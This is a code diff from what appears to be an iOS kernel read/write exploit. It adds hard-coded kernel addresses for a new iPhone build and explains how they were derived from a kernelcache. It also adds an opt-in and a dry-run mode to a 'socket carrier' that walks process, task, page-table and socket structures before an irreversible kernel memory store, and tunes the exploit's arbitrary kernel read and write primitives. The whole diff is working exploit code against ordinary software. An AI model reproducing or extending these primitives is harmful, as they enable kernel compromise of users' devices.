@@ -231,6 +231,41 @@ static const KRWSocketTarget kSocketTargets[] = {
     {"iphone12,8-24B156", 0xfffffff00acff058ULL,
      0xfffffff007c631b8ULL, 0xfffffff007c631c0ULL,
      0xfffffff00acc0038ULL},
+    // THE ONLY ROW IN THIS TABLE WITH A DERIVATION RECORD.  Derived 2026-12-28
+    // and validated first by re-deriving all four of the iphone12,8-24B156
+    // values above from that build's own kernelcache -- SHA-256
+    // 5d69eb50843f581d395f6f944c2628b04da2f10bbb62e28fc06467d674c06d17, the
+    // hash device_profiles/iphone12,8-24b156.json already records -- with this
+    // same method.  It reproduced all four exactly and independently landed on
+    // the three code addresses this file's own comment above names, so the
+    // method is checked against the original derivation and not just itself.
+    //   pidHashDescriptor   XNU smr_hash pid_hash.  Found by the proc_find
+    //                       idiom: ldr x8,[xN,#off] / lsr x9,x8,#48 /
+    //                       orr x8,x8,#0xff000000000000 / lsr x9,x25,x9 /
+    //                       add x8,x8,w9,uxtw #3 / ldur w9,[x8,#-0x40], which
+    //                       is krw.m's own shift, OR, mask, *8 and link-0x40
+    //                       instruction for instruction.  At
+    //                       0xfffffff00a6c69c8 (24B156: 0xfffffff00a665d84).
+    //   aperture pair       The PA->VA range walk: ldr x8,[x8,#c] then
+    //                       ldr w8,[x8] -- the double indirection on the count
+    //                       -- then add x11,x10,#0x10 and add x11,x11,#0x18,
+    //                       which are the length at +0x10 and the 24-byte
+    //                       stride this file assumes.  At 0xfffffff00a9e7cd8
+    //                       (24B156: 0xfffffff00a9886f4/0xfffffff00a988708).
+    //   socketDebug         XNU socket_debug, the SBLASTMBUFCHK guard:
+    //                       ldr w9,[x23,#off] / cbz w9 / add x1,x1,#imm where
+    //                       imm resolves to the "sbappendstream" __func__
+    //                       string.  At 0xfffffff00a74e310
+    //                       (24B156: 0xfffffff00a6edc20).
+    // Each was the UNIQUE match for its pattern in the whole __TEXT_EXEC, so
+    // none of them is a best-of-several guess.  Segments agree with the known
+    // rows: the aperture pair in __DATA_CONST, the hash descriptor and the
+    // debug flag in __DATA.  All four read zero in the static image, as all
+    // four of the 24B156 row's do, because every one is filled in at boot --
+    // which is also why none of them can be found by searching for a value.
+    {"iphone12,3-24A446", 0xfffffff00ad62f88ULL,
+     0xfffffff007c77070ULL, 0xfffffff007c77078ULL,
+     0xfffffff00ad23f78ULL},
 };
 
 static const KRWSocketTarget *SocketTargetForProfile(
@@ -243,6 +278,64 @@ static const KRWSocketTarget *SocketTargetForProfile(
             return &kSocketTargets[index];
     }
     return NULL;
+}
+
+// A ROW IN kSocketTargets IS NOT PERMISSION TO USE IT.
+// supportsStableSocketCarrier is read at seven places -- krw_api.m:229, 311,
+// 367, 424, 457 and 504, and krw.m:2391 -- and a YES rewires all of them at
+// once.  krw_init opens the carrier and then STOPS THE ANE, after which
+// kreadbuf and kwritebuf do not fall back: they answer KRWStatusNotReady.
+// Opening it costs about twenty SEQUENTIAL ANE reads, because the pid-hash
+// walk and the proc->task->map->pmap chain are pointer chases that cannot be
+// batched and this profile has no bulk session to batch them into (capability
+// bit 12 is clear in 0x29ff).  So a short proof run that issues three buffer
+// operations gets SLOWER by roughly the probe's cost, while a long-lived
+// server pays that once and then gets every operation for a syscall.  Which of
+// those two a caller is depends on the caller, not on this table, so adding a
+// row leaves the carrier inert and the choice stays explicit.
+static BOOL gSocketCarrierOptIn = NO;
+// THE DRY RUN IS THE WHOLE PROBE MINUS ONE INSTRUCTION.  Every read the carrier
+// needs happens -- the pid-hash walk, the proc -> procRO -> task -> map -> pmap
+// chain, both page-table roots, the three-level walk, the physical alias and its
+// marker read-back, the fd -> fileproc -> fileglob -> socket chain and the
+// receive-buffer flags -- and then it stops immediately before the one
+// irreversible act, the monotonic max store to socketAddress + 0x90 at the
+// write64MaxAtAddress below.  That store cannot be undone: max() never lowers.
+// Stopping in front of it costs the full probe time and risks nothing, because
+// setupWrites is still 0 there, so the cleanup path closes the descriptors and
+// unmaps the page with no repair to do.  It exists because the nine XNU struct
+// offsets the walk uses were all derived on 24B156 and this build is 24A446,
+// and because the only gate in front of that store is a weak
+// (sb_flags & 0x104) == 0x104 test that random data passes about one time in
+// eight.  Run the dry run first on any build whose offsets are not yet proven.
+static BOOL gSocketCarrierDryRun = NO;
+static BOOL gSocketCarrierEnvironmentChecked = NO;
+
+void KRWSetSocketCarrierEnabled(BOOL enabled) {
+    gSocketCarrierOptIn = enabled;
+    gSocketCarrierEnvironmentChecked = YES;
+}
+
+void KRWSetSocketCarrierDryRun(BOOL dryRun) {
+    gSocketCarrierDryRun = dryRun;
+    gSocketCarrierEnvironmentChecked = YES;
+}
+
+static BOOL SocketCarrierOptedIn(void) {
+    if (!gSocketCarrierEnvironmentChecked) {
+        gSocketCarrierEnvironmentChecked = YES;
+        const char *value = getenv("KRW_SOCKET_CARRIER");
+        if (value && (value[0] == '1' || value[0] == 'y' || value[0] == 'Y'))
+            gSocketCarrierOptIn = YES;
+        else if (value && value[0] == '2')
+            gSocketCarrierDryRun = YES;
+    }
+    return gSocketCarrierOptIn;
+}
+
+BOOL KRWSocketCarrierDryRunRequested(void) {
+    (void)SocketCarrierOptedIn();   // forces the one-time environment read
+    return gSocketCarrierDryRun && !gSocketCarrierOptIn;
 }
 
 static NSString *Hex64(uint64_t value) {
@@ -996,9 +1089,23 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
 - (BOOL)write64ExactAtAddress:(uint64_t)address
                          value:(uint64_t)value
                          error:(NSError **)error;
+// B1.  The 4-arg form lets ONE caller -- cleanWrite's store -- state what the
+// target already holds.  Every other caller keeps the 3-arg form, which passes
+// knownCurrentValid:NO and behaves exactly as before.
+- (BOOL)write64ExactAtAddress:(uint64_t)address
+                         value:(uint64_t)value
+                  knownCurrent:(uint64_t)knownCurrent
+             knownCurrentValid:(BOOL)knownCurrentValid
+                         error:(NSError **)error;
 - (BOOL)runProofWithError:(NSError **)error;
 - (BOOL)runSocketMbufProbeKeepingCarrier:(BOOL)keepCarrier
                                   error:(NSError **)error;
+/// dryRun walks every offset the carrier needs and stops immediately before the
+/// irreversible max store to socketAddress + 0x90.  Use it on any build whose
+/// nine XNU struct offsets have not been proven on that build.
+- (BOOL)runSocketMbufProbeKeepingCarrier:(BOOL)keepCarrier
+                                  dryRun:(BOOL)dryRun
+                                   error:(NSError **)error;
 @end
 
 static void KSLideLogToContext(void *opaque, const char *message) {
@@ -3690,6 +3797,15 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 - (BOOL)write64ExactAtAddress:(uint64_t)address
                          value:(uint64_t)value
                          error:(NSError **)error {
+    return [self write64ExactAtAddress:address value:value
+                         knownCurrent:0 knownCurrentValid:NO error:error];
+}
+
+- (BOOL)write64ExactAtAddress:(uint64_t)address
+                         value:(uint64_t)value
+                  knownCurrent:(uint64_t)knownCurrent
+             knownCurrentValid:(BOOL)knownCurrentValid
+                         error:(NSError **)error {
     uint64_t exactStart = mach_absolute_time();
     if (!(self.capabilities & KRWCapabilityArbitraryMappedWrite)) {
         return [self fail:
@@ -3725,7 +3841,48 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (UsesComposedExactWrite(_profile)) {
         // Clear the target first so the unsigned-max carrier produces the
         // requested value exactly. UINT64_MAX needs no destructive clear.
-        const BOOL transientTargetZero = value != UINT64_MAX;
+        //
+        // B1: NEITHER DOES A TARGET THE CALLER HAS ALREADY READ AS ZERO.
+        // max(0, v) == v for every v, so the clear in front of it moves no
+        // byte -- it only spends a zero64 model load (551 ms on the 4D47 run's
+        // TERMINUS store) and refills the ANE unload queue, which costs the
+        // following max store its post-gap discount as well.
+        //
+        // THIS IS NOT WHAT THE `DO NOT SKIP THE TRANSIENT CLEAR` BANNER
+        // FORBIDS.  That failure was prepareReadContextForTarget's retarget:
+        // an UNCONDITIONAL skip, in front of a LOWERING, with NO read-back,
+        // which left _readContextEnvelope assigned while the envelope had been
+        // raised 0x...37d0 -> 0x...37d8, so a read of 0x...3810 was served
+        // 0x...3818 on 2026-12-27.  Here the zero is proven by the caller's own
+        // verified read64AtAddress, and the per-qword code 74 read-back that
+        // follows this store is kept.  A stale snapshot fails SAFE: the only
+        // writer that can diverge originalWords behind cleanWrite's back is the
+        // read-sink collateral, and it writes zeros, so a stale nonzero keeps
+        // the clear and a stale zero is still zero.  If the target did change
+        // 0 -> nonzero, the monotonic max cannot lower it, the read-back
+        // mismatches and rollback runs -- loudly, not silently.
+        //
+        // DO NOT EXTEND THIS TO THE RETARGET.  Its envelope slots are never
+        // read back by anything, so a wrong one returns a neighbouring qword as
+        // the answer instead of failing.
+        const BOOL transientTargetZero =
+            (value != UINT64_MAX) && !(knownCurrentValid && knownCurrent == 0);
+        // B1 ELIDED THE CLEAR exactly when the old condition would have been
+        // true and the caller's verified snapshot says the target already holds
+        // zero.  Printed rather than inferred: without it the only evidence is
+        // an ABSENT "zero64 issued" line, and absence is the weakest reading of
+        // a log -- a clear can also go missing because the write took another
+        // route entirely.  This is a restatement of the line above, so it costs
+        // nothing and can never disagree with what actually happened.
+        // A REQUESTED ZERO TAKES THE SINK BRANCH BELOW BEFORE
+        // transientTargetZero is ever consulted, so on that path B1 elides
+        // nothing even though its own term is satisfied.  Reporting 1 there
+        // would be a field that claims a saving which did not happen -- worse
+        // than no field.  So exclude the sink branch explicitly: clear_elided
+        // is 1 only where the elision actually changed which carrier ran.
+        const BOOL clearElided =
+            !(value == 0 && _profile->zeroViaReadSinkBias != 0) &&
+            (value != UINT64_MAX) && knownCurrentValid && knownCurrent == 0;
         BOOL issued;
         if (value == 0 && _profile->zeroViaReadSinkBias != 0) {
             // The ONLY call site of the lowering carrier: a requested zero,
@@ -3748,9 +3905,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 @"write64_exact settle_ms=1200 route=%@", route]];
         }
         [self emit:[NSString stringWithFormat:
-            @"write64_exact PASS target=%@ value=%@ route=%@ transient_target_zero=%d zero_carrier_only=%d total_ms=%llu",
+            @"write64_exact PASS target=%@ value=%@ route=%@ transient_target_zero=%d zero_carrier_only=%d clear_elided=%d known_current_valid=%d total_ms=%llu",
             Hex64(address), Hex64(value), route, transientTargetZero,
-            value == 0, ElapsedMilliseconds(exactStart)]];
+            value == 0, clearElided, knownCurrentValid,
+            ElapsedMilliseconds(exactStart)]];
         return YES;
     }
     if (!_exactScratchReady &&
@@ -4441,16 +4599,23 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"KREAD DIAGNOSTIC_POISON relay=%@ decoded=%@",
             Hex64(relay), Hex64(0xfeedfacedeadbeefULL)]];
     }
+    // A3.  preflight_ms is 99.17% the two freeze max stores; the residual is
+    // 22-43 ms per read and nothing in any run has ever split it between the
+    // host_statistics64 syscalls and this file's F_FULLFSYNC barriers.  One
+    // timer settles it.  Ceiling if the barrier owns all of it: 158 ms.
+    uint64_t beforeSaveStart = mach_absolute_time();
     BOOL beforeSaved = DurableWriteData(
         [self relayArtifactURL:@"krw-relay-before.bin"], relayBefore);
+    uint64_t beforeSavedMs = ElapsedMilliseconds(beforeSaveStart);
 
     [self emit:[NSString stringWithFormat:
-        @"kread64 begin target=%@ relay=%@ control=%@ planes=%u/%u/%u/%u direct-copyout baseline_low=0x%08x baseline_high=0x%08x carrier_sha=%s baseline_saved=%d profiled_sink=1 redirect_route=%@ cache_mode=%@ setup_ms=%llu preflight_ms=%llu",
+        @"kread64 begin target=%@ relay=%@ control=%@ planes=%u/%u/%u/%u direct-copyout baseline_low=0x%08x baseline_high=0x%08x carrier_sha=%s baseline_saved=%d before_saved_ms=%llu profiled_sink=1 redirect_route=%@ cache_mode=%@ setup_ms=%llu preflight_ms=%llu",
         Hex64(address), Hex64(relay), Hex64(control),
         readSinkLowPlane, readSinkHighPlane,
         readContextLowPlane, readContextHighPlane,
         Read32(relayBefore, 0x48),
         Read32(relayBefore, 0x90), _profile->readTemplateSHA256, beforeSaved,
+        beforeSavedMs,
         h12NativeReadCarrier ? @"h12_native_contiguous4" : @"native_pair",
         _readPrimeOnly ? @"prime-only" : @"frozen", setupMs,
         ElapsedMilliseconds(preflightStart)]];
@@ -4713,12 +4878,35 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             BOOL finalLast = [self zero64AtAddress:control
                                              error:&finalLastError];
             if (finalCurrent && finalLast) {
-                // MEASURED, NOT FREE.  This settle has never been emitted, so
-                // every accounting of this row's fixed waits -- including the
-                // readme's -- has been one 900 ms sleep per read short.  Record
-                // it so the next run can price removing it.
-                finalUnfreezeMs = 900;
-                usleep(900 * 1000);
+                // PRICED, THEN REMOVED.  The readme asked for exactly this:
+                // report the settle "so the next run can price removing it".
+                // The 40CB run priced it at 900 ms x 6 reads = 5,400 ms and
+                // showed it waits for nothing.  Between this point and the
+                // return of this function there is no HostVMInfo64Copy, no
+                // loadModelData, no read64, no write64, no zero64 and no other
+                // usleep -- only emits, the code 38-43 gates, and comparisons
+                // over NSData already in hand.  The last kernel sample,
+                // relayRearmedCheck, is taken BEFORE the final disarm above.
+                //
+                // IT IS NOT A CLEAN 5,400.  Twice in that run the idle gap
+                // discounted the next max store, because a max issued after a
+                // gap with no intervening model load costs ~843 ms instead of
+                // ~1,724: read 3's control freeze cost 570 ms and read 5's
+                // ZEROPROB raise cost 1,190.  Removing the gap gives those
+                // 1,688 ms back to the carrier, so the true saving is 3,712 ms,
+                // not 5,400.
+                //
+                // KEEP THE FIELD.  final_unfreeze_ms=0 only proves the removal
+                // shipped.  What proves it was SAFE is skipped_zero_restores
+                // holding at 3 on all six reads.  If the final zero64's late
+                // H12 parser bookkeeping lands in relay +0xa0/+0xa8/+0xc0, the
+                // next read's relayBefore is what captures it -- and that is
+                // sampled BEFORE that read's pre-restore settle, not after, so
+                // nothing absorbs it.  The Read64(relayBefore, offset) == 0
+                // skip then collapses and each read pays three composed
+                // restores plus a retry round, about 6 s worse per read.
+                // Revert on skipped_zero_restores=0.
+                finalUnfreezeMs = 0;
             }
             resetCurrent = resetCurrent && finalCurrent;
             resetLast = resetLast && finalLast;
@@ -4727,13 +4915,30 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 resetCurrentError = finalCurrentError;
             if (!finalLast && !resetLastError)
                 resetLastError = finalLastError;
+            // A2.  republished_at_disarm is a whole-record RelayBytesEqual
+            // over 0x1a0 bytes, so the comment above guarantees it reads 0 and
+            // it has never been able to say anything.  These four fields are
+            // the slot-level question it was meant to ask, and they cost
+            // nothing: relayRearmed and relayAfter are NSData already in hand,
+            // Read32 returns 0 for nil, and there is no kernel access, model
+            // load or sleep here.
+            //
+            // WHAT THEY DO NOT PROVE.  This is measured with the restore loop
+            // still running, so it never observes a disarm whose result slots
+            // still hold the forged halves, and one sample cannot tell a
+            // kernel assignment from a monotonic refresh.  Necessary for any
+            // argument about dropping the loop; nowhere near sufficient.
             [self emit:[NSString stringWithFormat:
                 @"KREAD RESTORE_REFRESH profile=%s frozen=%d verified=%d "
                 @"controls_rearmed=%d skipped_zero_restores=%lu "
-                @"final_unfreeze_ms=%llu republished_at_disarm=%d",
+                @"final_unfreeze_ms=%llu republished_at_disarm=%d "
+                @"rearmed_low=0x%08x rearmed_high=0x%08x "
+                @"forged_low=0x%08x forged_high=0x%08x",
                 _profile->identifier, refreshFreezeCurrent, restoreVerified,
                 controlsRearmed, (unsigned long)skippedZeroRestores,
-                finalUnfreezeMs, relayRepublishedAtDisarm]];
+                finalUnfreezeMs, relayRepublishedAtDisarm,
+                Read32(relayRearmed, 0x48), Read32(relayRearmed, 0x90),
+                Read32(relayAfter, 0x48), Read32(relayAfter, 0x90)]];
         }
     }
     uint64_t restoreMs = ElapsedMilliseconds(restoreStart);
@@ -4818,7 +5023,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"kread64 PASS target=%@ value=%@ low=0x%08x high=0x%08x direct_copyout=1 relay_restore_mode=%@ transport=%@ setup_ms=%llu preflight_ms=%llu carrier_ms=%llu restore_ms=%llu total_ms=%llu",
         Hex64(address), Hex64(decoded), Read32(relayAfter, 0x48),
         Read32(relayAfter, 0x90),
-        _readPrimeOnly ? @"natural-refresh" : @"exact",
+        // A1.  This rendered "exact" on every read while the copyout line
+        // one emit earlier rendered "refresh-verified" for the same read,
+        // because it tested only _readPrimeOnly and never
+        // h12NativeReadCarrier.  Six reads of the 40CB run print both.
+        // Consistency only: h12NativeReadCarrier is itself a profile
+        // constant, so this does not make the line an observation.
+        _readPrimeOnly ? @"natural-refresh" :
+            (h12NativeReadCarrier ? @"refresh-verified" : @"exact"),
         completedLoad ? @"loaded" : [NSString stringWithFormat:
             @"post-store-code%ld-underlying%u-stage%u",
             (long)result.loadError.code, underlying.unsignedIntValue,
@@ -5619,7 +5831,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 }
 
 - (BOOL)supportsStableSocketCarrier {
-    return SocketTargetForProfile(_profile) != NULL;
+    return SocketCarrierOptedIn() && SocketTargetForProfile(_profile) != NULL;
 }
 
 - (BOOL)isStableSocketCarrierActive {
@@ -5644,9 +5856,19 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
 - (BOOL)runSocketMbufProbeKeepingCarrier:(BOOL)keepCarrier
                                   error:(NSError **)error {
+    return [self runSocketMbufProbeKeepingCarrier:keepCarrier
+                                           dryRun:NO
+                                            error:error];
+}
+
+- (BOOL)runSocketMbufProbeKeepingCarrier:(BOOL)keepCarrier
+                                  dryRun:(BOOL)dryRun
+                                   error:(NSError **)error {
     const KRWSocketTarget *target = SocketTargetForProfile(_profile);
     if (!self.ready || !target) {
-        return [self fail:@"socket carrier requires an exact 24B156 target"
+        return [self fail:
+            @"socket carrier requires an exact kSocketTargets row and the "
+            @"KRW_SOCKET_CARRIER opt-in"
                          code:89 error:error];
     }
 
@@ -5672,6 +5894,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t socketAddress = 0, savedQueue[6] = {0};
     uint64_t scratchAddress = 0, scratchBaseline = 0;
     unsigned setupWrites = 0;
+    BOOL dryRunStopped = NO;
     __block NSString *failure = nil;
     __block NSError *operationError = nil;
     __block NSUInteger reads = 0;
@@ -6011,6 +6234,33 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // send copies 48 app-supplied bytes through that tail. The copy
             // sets the count, first buffer, tail, and last-record link in
             // one operation before this thread calls receive.
+            if (dryRun) {
+                // Everything above this line was a read.  Report what each of
+                // the nine offsets actually produced so a wrong one is visible
+                // here instead of as a panic, then stop: the next statement is
+                // the irreversible store.
+                [self emit:[NSString stringWithFormat:
+                    @"SOCKET_MBUF_DRYRUN REACHED_STORE profile=%s "
+                    @"proc=%@ proc_ro=%@ task=%@ map=%@ pmap=%@ "
+                    @"root_va=%@ root_pa=%@ page_pa=%@ page_alias=%@ "
+                    @"papt_table=%@ ranges=%u "
+                    @"file_table=%@ fileproc=%@ fileglob=%@ socket=%@ "
+                    @"sb_flags=0x%08x socket_debug=0x%08x "
+                    @"would_store_to=%@ would_store_value=%@ reads=%lu",
+                    _profile->identifier,
+                    Hex64(selfProc), Hex64(procRO), Hex64(task), Hex64(map),
+                    Hex64(pmap), Hex64(rootVA), Hex64(rootPA),
+                    Hex64(pagePhysical), Hex64(pageAlias),
+                    Hex64(paptTable), rangeCount,
+                    Hex64(fileTable), Hex64(fileproc), Hex64(fileglob),
+                    Hex64(socketAddress),
+                    (uint32_t)flagsAndIdeal, (uint32_t)socketDebug,
+                    Hex64(socketAddress + 0x90), Hex64(pageAlias + 0x100),
+                    (unsigned long)reads]];
+                dryRunStopped = YES;
+                passed = YES;
+                break;
+            }
             setupWrites |= 1U << 4;
             if (![self write64MaxAtAddress:socketAddress + 0x90
                                    value:pageAlias + 0x100
@@ -6261,6 +6511,21 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             _bootstrapBufferedLogging = NO;
             [self flushTranscriptDurably];
         }
+    }
+    if (dryRunStopped) {
+        // setupWrites was still 0 at the break, so nothing needed repairing and
+        // the kernel saw only reads.  A dry run reports and returns; it never
+        // installs, and krw_init does not treat its failure as fatal, so the
+        // ANE path is left exactly as it was.
+        [self emit:[NSString stringWithFormat:
+            @"SOCKET_MBUF_DRYRUN PASS profile=%s socket=%@ "
+            @"irreversible_writes=0 setup_writes=%u carrier_installed=0",
+            _profile->identifier, Hex64(socketAddress), setupWrites]];
+        return YES;
+    }
+    if (dryRun) {
+        return [self fail:failure ?: @"socket carrier dry run stopped early"
+                         code:89 error:error];
     }
     if (keepCarrier) {
         if (!passed || !_socketCarrierActive || !scratchRestored) {
@@ -7204,6 +7469,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         [attempted addIndex:index];
         if (![self write64ExactAtAddress:wordAddress
                                    value:desiredWords[index]
+                            knownCurrent:originalWords[index]
+                       knownCurrentValid:YES
                                    error:&operationError]) {
             operationOK = NO;
             break;
